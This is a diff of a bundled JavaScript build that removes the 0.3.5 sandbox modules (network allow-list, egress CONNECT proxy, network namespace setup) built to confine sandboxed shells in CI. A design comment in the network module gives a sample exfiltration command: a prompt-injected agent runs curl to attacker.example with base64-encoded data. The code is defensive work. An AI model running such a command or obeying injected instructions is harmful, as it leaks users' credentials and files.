-* replaced could be replaced with one that hides less. An equal copy is a different host.
-*/
-function setSandboxHost(host) {
-	if (installed !== void 0) {
-		if (host === installed) return;
-		throw new Error("the sandbox already has a host: setSandboxHost may be called once per process");
-	}
-	const given = host.credentialEnv ?? {};
-	const credentials = Object.freeze({
-		names: names(given.names, "names"),
-		pointers: names(given.pointers, "pointers")
-	});
-	installed = host;
-	installedCredentials = credentials;
-}
-/** The installed host; throws when there is none, so nothing is sandboxed without it. */
-function getSandboxHost() {
-	if (installed === void 0) throw new Error("the sandbox has no host: call setSandboxHost before starting a sandboxed command");
-	return installed;
-}
-/**
-* The installed host's credential variables, as they were when it was set; throws when there is
-* no host. The one list both the shell's environment and the credential cover are made from.
-*/
-function hostCredentialEnv() {
-	getSandboxHost();
-	return installedCredentials;
-}
-// node_modules/.pnpm/@arkwarden+sandbox@0.3.5/node_modules/@arkwarden/sandbox/dist/home.js
+// node_modules/.pnpm/@arkwarden+sandbox@0.3.6/node_modules/@arkwarden/sandbox/dist/home.js
 /**
 * The home directory a sandboxed shell runs with.
 *
@@ -31879,774 +32836,6 @@ function privateHomeEnv(home) {
 /** the directories `privateHomeEnv` points at, each of which must exist before the command starts. */
 function privateHomeDirs(home) {
 	return Object.values(privateHomeEnv(home)).filter((dir) => dir !== home);
-}
-// node_modules/.pnpm/@arkwarden+sandbox@0.3.5/node_modules/@arkwarden/sandbox/dist/allowList.js
-/**
-* The syntax of a network allow-list: what an entry may be, how a written list is read, and the
-* policy a sandboxed command's network follows. Pure, with no imports, so a host's
-* configuration reader and its documentation can use it without starting anything. Which hosts
-* a product allows by default, and where its users write their own, stay with the product; the
-* mechanism that enforces a policy is `network.ts` and `egressProxy.ts`.
-*/
-const LABEL = "[a-z0-9]([a-z0-9-]{0,61}[a-z0-9])?";
-/** a hostname of two or more labels, or `*.` and one. A bare `*`, an IP and a one-label name are not entries. */
-const HOST_ENTRY = new RegExp(`^(\\*\\.)?${LABEL}(\\.${LABEL})+$`);
-/**
-* Country-code registries that sell names one level down (`example.co.uk`): a wildcard over
-* `<one of these>.<two letters>` covers every registrant of the country, not one owner.
-*/
-const COUNTRY_SECOND_LEVELS = /* @__PURE__ */ new Set([
-	"co",
-	"com",
-	"net",
-	"org",
-	"gov",
-	"edu",
-	"ac",
-	"or",
-	"ne",
-	"go",
-	"gob",
-	"ltd",
-	"plc",
-	"sch",
-	"mil",
-	"nom",
-	"id",
-	"int"
-]);
-/**
-* Hosting and platform domains under which anyone can register or create a name (the private
-* section of the public suffix list, the ones an allow-list is most likely to be tempted by). A
-* curated list, not the whole of it: the README tells an operator to list exact hosts.
-*/
-const SHARED_HOSTING_SUFFIXES = /* @__PURE__ */ new Set([
-	"github.io",
-	"githubusercontent.com",
-	"gitlab.io",
-	"amazonaws.com",
-	"s3.amazonaws.com",
-	"cloudfront.net",
-	"elasticbeanstalk.com",
-	"azurewebsites.net",
-	"blob.core.windows.net",
-	"cloudapp.azure.com",
-	"azureedge.net",
-	"azurefd.net",
-	"trafficmanager.net",
-	"appspot.com",
-	"web.app",
-	"firebaseapp.com",
-	"run.app",
-	"cloudfunctions.net",
-	"herokuapp.com",
-	"vercel.app",
-	"netlify.app",
-	"pages.dev",
-	"workers.dev",
-	"r2.dev",
-	"onrender.com",
-	"fly.dev",
-	"ngrok.io",
-	"ngrok-free.app",
-	"trycloudflare.com",
-	"blogspot.com",
-	"wordpress.com",
-	"myshopify.com",
-	"repl.co",
-	"glitch.me",
-	"surge.sh"
-]);
-/** is `base` (a name without its `*.`) a suffix under which names are sold or handed out to anyone? */
-function isPublicSuffix(base) {
-	if (SHARED_HOSTING_SUFFIXES.has(base)) return true;
-	const labels = base.split(".");
-	return labels.length === 2 && (labels[1] ?? "").length === 2 && COUNTRY_SECOND_LEVELS.has(labels[0] ?? "");
-}
-/**
-* is `entry` a valid allow-list entry as written (already lower-case)? A wildcard over a public
-* suffix (`*.co.uk`, `*.github.io`, `*.amazonaws.com`) is not: anyone can register under one, so
-* it would admit a host an attacker owns. An exact host there is the operator's choice.
-*/
-function isShellNetworkHost(entry) {
-	if (entry.length > 253 || !HOST_ENTRY.test(entry)) return false;
-	const last = entry.slice(entry.lastIndexOf(".") + 1);
-	if (!/[a-z]/.test(last)) return false;
-	return !(entry.startsWith("*.") && isPublicSuffix(entry.slice(2)));
-}
-/**
-* Throw for the first entry of `hosts` that is not a valid allow-list entry. The parser leaves such
-* entries out of what it reads; this is for a host that builds the list itself, so an entry that
-* gets as far as the proxy is refused rather than quietly enforced.
-*/
-function assertShellNetworkHosts(hosts) {
-	for (const entry of hosts) if (typeof entry !== "string" || !isShellNetworkHost(entry)) throw new Error(`the shell network allow-list entry ${JSON.stringify(entry)} is not valid (a lower-case host name, or "*." and one; never a bare "*", an IP address or a wildcard over a public suffix such as "*.co.uk"); refusing to start with it`);
-}
-// node_modules/.pnpm/@arkwarden+sandbox@0.3.5/node_modules/@arkwarden/sandbox/dist/egressProxy.js
-/**
-* The one way out of a sandboxed shell's network namespace.
-*
-* The sandboxed shell has no interface but a loopback, so it cannot open a
-* socket to anything. A small relay inside the namespace forwards its proxy
-* traffic to a unix socket, and this server sits on the other end of that
-* socket, OUTSIDE the sandbox, in the host process. It speaks only HTTP
-* CONNECT and decides every tunnel itself:
-*
-*   - the target must be a hostname that is on the allow-list. An IP literal in
-*     any spelling, and any port but 443, is refused before the list is read;
-*   - the name is resolved HERE and every address it resolves to must be public
-*     (not loopback, private, link-local, the cloud metadata address, CGNAT,
-*     multicast, a ULA, or a v6 transition form that embeds one). One bad
-*     address refuses the whole name, so an attacker's record set cannot hide a
-*     private target behind a public one;
-*   - the tunnel is opened to the address that was just checked, never to the
-*     name again, so a DNS answer that changes between the check and the connect
-*     (rebinding) is not followed.
-*
-* Plain `http://` requests are refused outright: the proxy tunnels TLS and
-* never reads or rewrites a request, so there is nothing in it to forward.
-*
-* Every refusal is counted by host, so the host can name what a run needed and
-* whoever owns the allow-list can add it.
-*
-* Parameters that replace product constants: `label` (`EgressProxyOptions`), the
-* name the refusal status line gives the allow-list's owner.
-*/
-/** the only port a tunnel may reach: the proxy carries HTTPS, nothing else. */
-const ALLOWED_PORT = 443;
-/** how many distinct host and reason pairs a proxy remembers; the rest are counted under `OTHER_HOSTS`. */
-const MAX_REFUSED_HOSTS = 200;
-/** the host name a summary shows for the refusals past the cap. */
-const OTHER_HOSTS = "(other hosts)";
-/** lower-case, one trailing dot removed: how a name is compared to the list. */
-function normalizeHost(raw) {
-	const lower = raw.trim().toLowerCase();
-	return lower.endsWith(".") ? lower.slice(0, -1) : lower;
-}
-/**
-* Does `host` match an allow-list entry? An entry is an exact hostname, or
-* `*.name`, which covers every subdomain of `name` at any depth and not `name`
-* itself (list it too when both are wanted). Entries are validated on the way in
-* (`parseShellNetworkHosts` in `allowList.ts`); this only compares.
-*/
-function hostAllowed(host, entries) {
-	for (const entry of entries) if (entry.startsWith("*.")) {
-		if (host.endsWith(entry.slice(1))) return true;
-	} else if (host === entry) return true;
-	return false;
-}
-const NON_PUBLIC = new BlockList();
-const V4_RANGES = [
-	["0.0.0.0", 8],
-	["10.0.0.0", 8],
-	["100.64.0.0", 10],
-	["127.0.0.0", 8],
-	["169.254.0.0", 16],
-	["172.16.0.0", 12],
-	["192.0.0.0", 24],
-	["192.0.2.0", 24],
-	["192.88.99.0", 24],
-	["192.168.0.0", 16],
-	["198.18.0.0", 15],
-	["198.51.100.0", 24],
-	["203.0.113.0", 24],
-	["224.0.0.0", 4],
-	["240.0.0.0", 4]
-];
-const V6_RANGES = [
-	["::", 128],
-	["::1", 128],
-	["::", 96],
-	["64:ff9b::", 96],
-	["64:ff9b:1::", 48],
-	["100::", 64],
-	["2001::", 32],
-	["2001:2::", 48],
-	["2001:db8::", 32],
-	["2002::", 16],
-	["3fff::", 20],
-	["5f00::", 16],
-	["fc00::", 7],
-	["fe80::", 10],
-	["fec0::", 10],
-	["ff00::", 8]
-];
-for (const [net, prefix] of V4_RANGES) NON_PUBLIC.addSubnet(net, prefix, "ipv4");
-for (const [net, prefix] of V6_RANGES) NON_PUBLIC.addSubnet(net, prefix, "ipv6");
-/** true when `address` is a global unicast address the shell may be given a tunnel to. */
-function isPublicAddress(address) {
-	const family = isIP(address);
-	if (family === 0) return false;
-	return !NON_PUBLIC.check(address, family === 4 ? "ipv4" : "ipv6");
-}
-/** an IP literal in any spelling a resolver or URL parser would take for one. */
-function looksLikeIpLiteral(host) {
-	if (isIP(host) !== 0) return true;
-	return /^(0x[0-9a-f]*|[0-9]+)(\.(0x[0-9a-f]*|[0-9]+))*$/i.test(host);
-}
-/** split a CONNECT authority into host and port, or null when it is not `host:port`. */
-function splitAuthority(authority) {
-	const text = authority.trim();
-	if (text.startsWith("[")) {
-		const end = text.indexOf("]");
-		if (end < 0) return null;
-		const rest = text.slice(end + 1);
-		if (!/^:\d{1,5}$/.test(rest)) return null;
-		return {
-			host: text.slice(1, end),
-			port: Number(rest.slice(1))
-		};
-	}
-	const colon = text.lastIndexOf(":");
-	if (colon <= 0) return null;
-	const port = text.slice(colon + 1);
-	if (!/^\d{1,5}$/.test(port)) return null;
-	return {
-		host: text.slice(0, colon),
-		port: Number(port)
-	};
-}
-/** how long a name gets to resolve before the CONNECT is refused. */
-const RESOLVE_TIMEOUT_MS = 5e3;
-const systemResolve = (host) => promises$1.lookup(host, {
-	all: true,
-	verbatim: true
-});
-/** a name refused for a reason; the host is only echoed back when it is safe to print. */
-function refuse(host, reason, detail) {
-	return {
-		allowed: false,
-		host,
-		reason,
-		detail
-	};
-}
-/**
-* Decide one CONNECT authority. Pure but for the resolver, which is injected so
-* the rebinding and private-address cases are testable without a network.
-*/
-async function vetConnectTarget(authority, opts) {
-	const parts = splitAuthority(authority);
-	if (!parts) return refuse("", "bad-target", "the CONNECT target is not host:port");
-	const host = normalizeHost(parts.host);
-	if (looksLikeIpLiteral(host) || authority.trim().startsWith("[")) return refuse(host, "ip-literal", "IP addresses are never allowed; use a hostname");
-	if (!/^[a-z0-9.-]+$/.test(host) || host.startsWith(".") || host.includes("..")) return refuse("", "bad-target", "the CONNECT target is not a plain hostname");
-	if (parts.port !== ALLOWED_PORT) return refuse(host, "bad-port", `only port ${ALLOWED_PORT} is allowed`);
-	if (!hostAllowed(host, opts.hosts)) return refuse(host, "not-allowed", "the host is not on the shell network allow-list");
-	let addresses;
-	let timer;
-	try {
-		const answer = (opts.resolve ?? systemResolve)(host);
-		const timedOut = new Promise((_, reject) => {
-			timer = setTimeout(() => reject(/* @__PURE__ */ new Error("the resolver did not answer in time")), opts.resolveTimeoutMs ?? RESOLVE_TIMEOUT_MS);
-		});
-		addresses = await Promise.race([answer, timedOut]);
-	} catch (error) {
-		return refuse(host, "dns-failed", `the name did not resolve (${errorMessage(error)})`);
-	} finally {
-		clearTimeout(timer);
-	}
-	const first = addresses[0];
-	if (!first) return refuse(host, "dns-failed", "the name resolved to no address");
-	if (addresses.find((a) => !isPublicAddress(a.address))) return refuse(host, "private-address", `the name resolves to a non-public address`);
-	const vetted = addresses.map((a) => ({
-		address: a.address,
-		family: a.family === 6 ? 6 : 4
-	}));
-	return {
-		allowed: true,
-		host,
-		address: first.address,
-		family: first.family === 6 ? 6 : 4,
-		addresses: vetted
-	};
-}
-/** how long one address gets to answer before the next vetted one is tried. */
-const CONNECT_TIMEOUT_MS = 5e3;
-/** how many of a name's vetted addresses a tunnel tries before it answers 502. */
-const MAX_DIAL_ATTEMPTS = 4;
-const IDLE_TIMEOUT_MS = 12e4;
-const MAX_TUNNELS = 256;
-/** a short status line a client prints when a tunnel is refused. */
-function refusalStatus(verdict, label) {
-	return `Refused by the ${label ? `${label} ` : ""}shell network allow-list (${verdict.reason})`;
-}
-/** safe to print in a log line or a Markdown table: a hostname, or a placeholder. */
-function displayHost(host) {
-	return /^[a-z0-9.-]{1,253}$/.test(host) ? host : "(not a hostname)";
-}
-function refuseTunnel(socket, verdict, status, label) {
-	const body = `${refusalStatus(verdict, label)}: ${verdict.detail}\n`;
-	socket.end(`HTTP/1.1 ${status} ${refusalStatus(verdict, label)}\r\nContent-Type: text/plain\r\nContent-Length: ${Buffer.byteLength(body)}\r\nConnection: close\r\n\r\n${body}`);
-}
-/** Start the proxy on `socketPath` (owner-only). Resolves once it is listening. */
-async function startEgressProxy(opts) {
-	assertShellNetworkHosts(opts.hosts);
-	const hosts = Object.freeze([...opts.hosts]);
-	if (opts.label !== void 0 && !/^[\x20-\x7e]*$/.test(opts.label)) throw new Error(`the egress proxy's label ${JSON.stringify(opts.label)} is not printable ASCII; refusing to start it`);
-	const refused = /* @__PURE__ */ new Map();
-	const tunnels = /* @__PURE__ */ new Set();
-	let allowedTunnels = 0;
-	const record = (verdict) => {
-		const host = displayHost(verdict.host);
-		const key = `${host}\u0000${verdict.reason}`;
-		const seen = refused.get(key);
-		if (seen) seen.count += 1;
-		else if (refused.size < MAX_REFUSED_HOSTS) refused.set(key, {
-			host,
-			reason: verdict.reason,
-			count: 1
-		});
-		else {
-			const otherKey = `\u0000other\u0000${verdict.reason}`;
-			const other = refused.get(otherKey);
-			if (other) other.count += 1;
-			else refused.set(otherKey, {
-				host: OTHER_HOSTS,
-				reason: verdict.reason,
-				count: 1
-			});
-		}
-		opts.onRefused?.({
-			...verdict,
-			host
-		});
-	};
-	const server = createServer((req, res) => {
-		let host = "";
-		try {
-			host = normalizeHost(new URL(req.url ?? "").hostname);
-		} catch {}
-		const verdict = refuse(host, "plain-http", "plain http is not proxied; use https");
-		record(verdict);
-		const body = `${refusalStatus(verdict, opts.label)}: ${verdict.detail}\n`;
-		res.writeHead(403, refusalStatus(verdict, opts.label), {
-			"Content-Type": "text/plain",
-			"Content-Length": Buffer.byteLength(body),
-			Connection: "close"
-		});
-		res.end(body);
-	});
-	server.maxConnections = MAX_TUNNELS;
-	server.headersTimeout = 1e4;
-	server.requestTimeout = 1e4;
-	server.on("connect", (req, client, head) => {
-		client.on("error", () => client.destroy());
-		(async () => {
-			const verdict = await vetConnectTarget(req.url ?? "", {
-				hosts,
-				...opts.resolve ? { resolve: opts.resolve } : {},
-				...opts.resolveTimeoutMs !== void 0 ? { resolveTimeoutMs: opts.resolveTimeoutMs } : {}
-			});
-			if (!verdict.allowed) {
-				record(verdict);
-				refuseTunnel(client, verdict, 403, opts.label);
-				return;
-			}
-			const open = opts.openUpstream ?? defaultOpen;
-			const candidates = verdict.addresses.slice(0, MAX_DIAL_ATTEMPTS);
-			let upstream;
-			let timer;
-			const finish = () => {
-				clearTimeout(timer);
-				tunnels.delete(client);
-				if (upstream) tunnels.delete(upstream);
-				client.destroy();
-				upstream?.destroy();
-			};
-			const dial = (index) => {
-				const target = candidates[index];
-				if (!target || client.destroyed) {
-					finish();
-					return;
-				}
-				let socket;
-				try {
-					socket = open(target.address, target.family);
-				} catch {
-					if (!client.destroyed) client.end("HTTP/1.1 502 Bad Gateway\r\nConnection: close\r\nContent-Length: 0\r\n\r\n");
-					finish();
-					return;
-				}
-				upstream = socket;
-				tunnels.add(socket);
-				timer = setTimeout(() => socket.destroy(/* @__PURE__ */ new Error("connect timeout")), CONNECT_TIMEOUT_MS);
-				let established = false;
-				socket.once("connect", () => {
-					clearTimeout(timer);
-					established = true;
-					allowedTunnels += 1;
-					client.write("HTTP/1.1 200 Connection Established\r\n\r\n");
-					if (head.length > 0) socket.write(head);
-					client.pipe(socket);
-					socket.pipe(client);
-					client.setTimeout(IDLE_TIMEOUT_MS, finish);
-					socket.setTimeout(IDLE_TIMEOUT_MS, finish);
-				});
-				let failed = false;
-				const fail = () => {
-					if (established) {
-						finish();
-						return;
-					}
-					if (failed) return;
-					failed = true;
-					clearTimeout(timer);
-					tunnels.delete(socket);
-					socket.destroy();
-					if (index + 1 < candidates.length && !client.destroyed) {
-						dial(index + 1);
-						return;
-					}
-					if (!client.destroyed) client.end("HTTP/1.1 502 Bad Gateway\r\nConnection: close\r\nContent-Length: 0\r\n\r\n");
-					finish();
-				};
-				socket.on("error", fail);
-				socket.on("close", fail);
-			};
-			tunnels.add(client);
-			client.on("close", finish);
-			dial(0);
-		})().catch(() => {
-			client.destroy();
-		});
-	});
-	await new Promise((resolve, reject) => {
-		server.once("error", reject);
-		server.listen(opts.socketPath, () => {
-			server.off("error", reject);
-			resolve();
-		});
-	});
-	chmodSync(opts.socketPath, 384);
-	server.unref();
-	return {
-		socketPath: opts.socketPath,
-		refused: () => [...refused.values()].sort((a, b) => b.count - a.count),
-		allowedCount: () => allowedTunnels,
-		close: () => new Promise((resolve) => {
-			for (const socket of tunnels) socket.destroy();
-			server.close(() => resolve());
-		})
-	};
-}
-function defaultOpen(address, family) {
-	return connect({
-		host: address,
-		port: ALLOWED_PORT,
-		family
-	});
-}
-// node_modules/.pnpm/@arkwarden+sandbox@0.3.5/node_modules/@arkwarden/sandbox/dist/network.js
-/**
-* The network of a sandboxed shell.
-*
-* THE PROBLEM. Anything a sandboxed command can read it can send: a prompt-injected agent
-* that has read a configuration file runs `curl https://attacker.example/?d=<base64>`.
-* The sandbox's mount and PID namespaces do not touch the network.
-*
-* THE POLICY. In CI the shell (and anything else run in the same sandbox) is started in its
-* OWN network namespace, which has no interface but a loopback. The one route out is a
-* CONNECT proxy the host runs outside the sandbox (`egressProxy.ts`) that tunnels only to
-* allow-listed hostnames. Inside the namespace a tiny relay turns a loopback TCP port into a
-* connection to that proxy's unix socket, and `HTTPS_PROXY` points the tools at it. A
-* filesystem socket is how the proxy crosses the namespace boundary, because it does not
-* depend on a veth pair, routing or root-owned firewall state.
-*
-* ONE SOCKET PER COMMAND. A unix socket crosses network namespaces, and every proxy of the
-* run (the shell's, and the narrower ones some commands are given) listens in one
-* directory as the same user the commands run as. So the directory is never visible to a
-* command: inside its mount namespace the launcher binds the ONE socket the command is
-* entitled to onto a fixed mountpoint outside the directory ({@link egressBoundSocketPath})
-* and covers the whole directory with an empty tmpfs, and the relay connects to the
-* mountpoint. A command that has no route gets the cover and no socket. A proxy started
-* after a command did is in a directory that command no longer sees.
-*
-* The allow-list is the host's ({@link configureShellNetwork}); until the host sets one it
-* is empty, so nothing is let through. Which hosts a product allows by default, and where its
-* users add their own, stay with the product.
-*
-* FAIL CLOSED. When the runner cannot give the shell its own network namespace the runner
-* refuses to start it, unless the policy is `open`, the one explicit opt-out, which runs the
-* shell with the host network.
-*
-* Parameters that replace product constants, all from the host (`host.ts`): `label` (the
-* prefix of the relay's start-up error), `tempDir` (where the sockets live), and
-* `egressRefusedMessage`, `egressStartedMessage`, `scopedEgressStartedMessage` and
-* `openNetworkMessage` (what is logged). The run summary built from {@link refusedEgress} and
-* {@link shellNetworkUnavailable} is the host's to word.
-*/
-/** the policy until the host sets one: the allow-list, with nothing on it. */
-function emptyShellNetworkPolicy() {
-	return {
-		mode: "allowlist",
-		hosts: [],
-		extra: []
-	};
-}
-let policy = emptyShellNetworkPolicy();
-let announced = false;
-/** set the policy for this run. Called once, when the host knows it. */
-function configureShellNetwork(next) {
-	if (proxy !== void 0 && hostsKey(next.hosts) !== hostsKey(policy.hosts)) throw new Error("the shell network allow-list cannot change once its proxy has started; configure it before the first command runs");
-	if (next.mode === "allowlist") assertShellNetworkHosts(next.hosts);
-	policy = {
-		mode: next.mode,
-		hosts: [...next.hosts],
-		extra: [...next.extra ?? []]
-	};
-	announced = false;
-}
-function shellNetworkPolicy() {
-	return policy;
-}
-/** the loopback port the relay listens on inside a shell's own namespace. Each namespace has its own, so it cannot collide. */
-const SANDBOX_PROXY_PORT = 3128;
-/**
-* The relay: a loopback TCP port in the namespace piped to the proxy's unix
-* socket. Plain JS run with the host's own node (`node -e`); argv is the port
-* and the socket path. It forwards bytes and decides nothing.
-*/
-const RELAY_SOURCE = "const net=require(\"node:net\");const[port,sock]=process.argv.slice(1);net.createServer((c)=>{const u=net.connect(sock);const d=()=>{c.destroy();u.destroy()};c.on(\"error\",d);u.on(\"error\",d);c.on(\"close\",d);u.on(\"close\",d);c.pipe(u);u.pipe(c)}).listen(Number(port),\"127.0.0.1\");";
-/** the exit status the namespace startup uses when the relay never came up. */
-const NETNS_STARTUP_FAILED = 97;
-function quote(s) {
-	return `'${s.replace(/'/g, "'\\''")}'`;
-}
-/**
-* Bash that runs inside the new namespace, before the user's command: bring the
-* loopback up, start the relay (as the unprivileged user when `dropArgs` are
-* given, so a root process never runs a binary the user can write), and wait
-* until it accepts a connection. A relay that does not come up exits the shell
-* with {@link NETNS_STARTUP_FAILED} rather than leaving a shell with no network
-* and no explanation; its message starts with `label` when one is given.
-*/
-function netnsStartupScript(opts) {
-	const drop = opts.dropArgs ? `setpriv ${opts.dropArgs.join(" ")} ` : "";
-	const prefix = opts.label ? `${opts.label}: ` : "";
-	return [
-		"ip link set lo up 2>/dev/null || ifconfig lo up 2>/dev/null;",
-		`${drop}${quote(opts.nodePath)} -e ${quote(RELAY_SOURCE)} ${SANDBOX_PROXY_PORT} ${quote(opts.socketPath)} >/dev/null 2>&1 &`,
-		"ready=0;",
-		`for _ in {1..50}; do if (exec 3<>/dev/tcp/127.0.0.1/${SANDBOX_PROXY_PORT}) 2>/dev/null; then ready=1; break; fi; sleep 0.1; done;`,
-		`[ "$ready" = 1 ] || { echo ${quote(`${prefix}the shell's network relay did not start`)} >&2; exit ${NETNS_STARTUP_FAILED}; };`
-	].join(" ");
-}
-/** the proxy variables the shell's tools read, pointed at the relay. */
-function shellProxyEnv() {
-	const url = `http://127.0.0.1:${SANDBOX_PROXY_PORT}`;
-	const noProxy = "localhost,127.0.0.1,::1";
-	return {
-		HTTP_PROXY: url,
-		HTTPS_PROXY: url,
-		http_proxy: url,
-		https_proxy: url,
-		NO_PROXY: noProxy,
-		no_proxy: noProxy,
-		NODE_USE_ENV_PROXY: "1"
-	};
-}
-let proxy;
-let started;
-let proxyDir;
-let boundSocket;
-let boundIdentity;
-/** the file each proxy socket was when the run started it, by path (see {@link recordEgressSocket}). */
-const socketIdentities = /* @__PURE__ */ new Map();
-const scoped = /* @__PURE__ */ new Map();
-const scopedStarted = /* @__PURE__ */ new Map();
-/** a short, owner-only directory for the socket; unix socket paths top out near 108 bytes. */
-function socketDir() {
-	const base = getSandboxHost().tempDir() || tmpdir();
-	const dir = mkdtempSync(join(base, "egress-"));
-	if (join(dir, "proxy.sock").length <= 100) return dir;
-	rmSync(dir, {
-		recursive: true,
-		force: true
-	});
-	return mkdtempSync(join(tmpdir(), "sandbox-egress-"));
-}
-/**
-* `device:inode`. An inode number alone is not an identity if a freed one can be handed to the
-* next file made, so each file named is kept from being freed for the run: the mountpoint by
-* a descriptor the host holds open (see {@link makeMountpoint}), each proxy socket by the
-* proxy listening on it (a bound unix socket pins its inode even once the path is unlinked).
-* The launcher also requires the type the host saw. No timestamp is part of it: the host's
-* own user can change them on files it owns, and a runner's `stat` may not print them the way
-* Node reads them.
-*/
-function identityOf(st) {
-	return `${st.dev}:${st.ino}`;
-}
-/**
-* Make the empty file the launcher binds a socket onto. Made exclusively (`wx`: it never opens
-* a file, or follows a link, that is already there), and a path someone else got to first is
-* removed and made again, so the file a command later finds is the one the run made.
-*/
-function makeMountpoint(path) {
-	for (let attempt = 0;; attempt++) try {
-		const fd = openSync(path, "wx", 384);
-		try {
-			return identityOf(fstatSync(fd, { bigint: true }));
-		} catch (err) {
-			closeSync(fd);
-			throw err;
-		}
-	} catch (err) {
-		if (err.code !== "EEXIST" || attempt > 0) throw err;
-		rmSync(path, { force: true });
-	}
-}
-/**
-* The directory the proxies' sockets live in, made on first ask and kept for the run. Every
-* sandboxed command gets it covered with an empty filesystem (see
-* {@link egressBoundSocketPath} for how the one proxy it may use stays reachable): a unix
-* socket crosses network namespaces, so each proxy would otherwise be a way out for every
-* command, whatever hosts that command was meant to reach. Made before any sandboxed
-* command starts, whether or not a proxy ever does, so every command can be given the cover
-* and none can find a socket when it appears later.
-*/
-function egressSocketDir() {
-	if (proxyDir !== void 0) return proxyDir;
-	const dir = socketDir();
-	proxyDir = dir;
-	const bound = `${dir}-bound`;
-	boundIdentity = makeMountpoint(bound);
-	boundSocket = bound;
-	process.once("exit", () => {
-		try {
-			rmSync(dir, {
-				recursive: true,
-				force: true
-			});
-			rmSync(bound, { force: true });
-		} catch {}
-	});
-	return dir;
-}
-/**
-* Where a sandboxed command finds its proxy: a file outside {@link egressSocketDir}, that
-* the launcher binds the command's own proxy socket onto inside the command's mount
-* namespace. The relay connects here, and nothing else in the run's socket directory is
-* visible to the command.
-*/
-function egressBoundSocketPath() {
-	egressSocketDir();
-	return boundSocket ?? "";
-}
-/**
-* The file the mountpoint is, as the run made it (`device:inode`). The launcher opens the
-* mountpoint as root and binds onto that handle only if it is this very file, so one swapped
-* in by another process of the host's user, whatever it is, is refused rather than trusted.
-*/
-function egressBoundIdentity() {
-	egressSocketDir();
-	return boundIdentity ?? "";
-}
-/**
-* Remember which file the proxy socket at `path` is, now that the host has made it. The
-* launcher checks the socket it binds against this, so a path another process of the host's
-* user swapped for a link, or for another proxy's socket, is never bound. Returns the identity.
-*/
-function recordEgressSocket(path) {
-	const st = lstatSync(path, { bigint: true });
-	const file = {
-		identity: identityOf(st),
-		socket: st.isSocket()
-	};
-	socketIdentities.set(path, file);
-	return file.identity;
-}
-/** the identity {@link recordEgressSocket} noted for `path`, if the run made that socket. */
-function egressSocketIdentity(path) {
-	return socketIdentities.get(path);
-}
-/** how many distinct refused hosts one proxy logs; a hostile tree chooses the names, so each new one would be a new line. */
-const MAX_LOGGED_REFUSALS = 200;
-/** one proxy's refusals, logged once per host and reason, and only the first `MAX_LOGGED_REFUSALS`: a retrying installer or a tree inventing names would otherwise fill the log. */
-function refusalLogger() {
-	const refusedOnce = /* @__PURE__ */ new Set();
-	return (verdict) => {
-		const key = `${verdict.host}\u0000${verdict.reason}`;
-		if (refusedOnce.has(key)) return;
-		if (refusedOnce.size >= MAX_LOGGED_REFUSALS) {
-			if (refusedOnce.size === MAX_LOGGED_REFUSALS) {
-				refusedOnce.add(key);
-				log$1.warning(`» shell network: further refused hosts are not listed here (${MAX_LOGGED_REFUSALS} already were); the run summary counts them`);
-			}
-			return;
-		}
-		refusedOnce.add(key);
-		const message = getSandboxHost().egressRefusedMessage;
-		log$1.warning(message ? message(verdict.host, verdict.reason) : `» shell network: refused ${displayHost(verdict.host)} (${verdict.reason})`);
-	};
-}
-/** Start the proxy once for the run (idempotent) and return it. */
-function ensureEgressProxy() {
-	proxy ??= (async () => {
-		const dir = egressSocketDir();
-		const hosts = [...policy.hosts];
-		const host = getSandboxHost();
-		const instance = await startEgressProxy({
-			socketPath: join(dir, "proxy.sock"),
-			hosts,
-			label: host.label,
-			onRefused: refusalLogger()
-		});
-		started = instance;
-		recordEgressSocket(instance.socketPath);
-		log$1.info(host.egressStartedMessage ? host.egressStartedMessage(hosts.length) : `» shell network: the shell runs in its own network namespace; ${hosts.length} allow-listed hosts, everything else is refused`);
-		return instance;
-	})();
-	return proxy;
-}
-/** the same hosts, whatever the order: a proxy is shared by the commands that were given the same list. */
-function hostsKey(hosts) {
-	return [...new Set(hosts)].sort().join("\n");
-}
-/** does `hosts` name what the run's own allow-list does? Then its proxy serves it. */
-function isRunPolicy(hosts) {
-	return hostsKey(hosts) === hostsKey(policy.hosts);
-}
-/**
-* The proxy for a command that gets a narrower allow-list than the shell's (code that holds
-* credentials the shell does not), started once per distinct list. A list equal to
-* the run's own is the run's proxy. Each has its own socket in the covered directory, so the
-* command is given the one that allows exactly its hosts and no other.
-*/
-function ensureScopedEgressProxy(hosts) {
-	if (isRunPolicy(hosts)) return ensureEgressProxy();
-	const key = hostsKey(hosts);
-	let pending = scoped.get(key);
-	if (!pending) {
-		const list = [...new Set(hosts)];
-		pending = (async () => {
-			const host = getSandboxHost();
-			const instance = await startEgressProxy({
-				socketPath: join(egressSocketDir(), `proxy-${scoped.size}.sock`),
-				hosts: list,
-				label: host.label,
-				onRefused: refusalLogger()
-			});
-			scopedStarted.set(key, instance);
-			recordEgressSocket(instance.socketPath);
-			log$1.info(host.scopedEgressStartedMessage ? host.scopedEgressStartedMessage(list.length) : `» shell network: a command gets its own allow-list of ${list.length} hosts`);
-			return instance;
-		})();
-		scoped.set(key, pending);
-	}
-	return pending;
-}
-/** the proxy's socket, when it is up. The sync spawn path needs it already started. */
-function egressSocketPath(hosts) {
-	if (hosts === void 0 || isRunPolicy(hosts)) return started?.socketPath;
-	return scopedStarted.get(hostsKey(hosts))?.socketPath;
-}
-/** warn once that the restriction is off, because the policy says so. */
-function announceOpenShellNetwork() {
-	if (announced) return;
-	announced = true;
-	log$1.warning(getSandboxHost().openNetworkMessage ?? "» shell network: the policy is open, so the sandboxed shell has unrestricted network access and anything it can read can be sent out of the run");
 }
 // node_modules/.pnpm/semver@7.8.6/node_modules/semver/internal/constants.js
 var require_constants = /* @__PURE__ */ __commonJSMin(((exports, module) => {
@@ -34372,7 +34561,7 @@ var require_subset = /* @__PURE__ */ __commonJSMin(((exports, module) => {
 function packageManagerBinDir(tmpdir) {
 	return join(tmpdir, "pm-bin");
 }
-// node_modules/.pnpm/@arkwarden+sandbox@0.3.5/node_modules/@arkwarden/sandbox/dist/workspaceCredentials.js
+// node_modules/.pnpm/@arkwarden+sandbox@0.3.6/node_modules/@arkwarden/sandbox/dist/workspaceCredentials.js
 /**
 * Credential files a workflow step left in the workspace or the runner's temp dir, hidden from
 * the sandboxed shell the same way `homeSealCommands` hides the ones under the runner's home.
@@ -34386,9 +34575,12 @@ function packageManagerBinDir(tmpdir) {
 * `azure/login` leave web-identity token files and config directories, `actions/setup-node`
 * writes an `.npmrc` with its token under the temp dir. Two sources are covered:
 *
-*   1. files and directories the environment points at (`CREDENTIAL_POINTER_VARS`), and
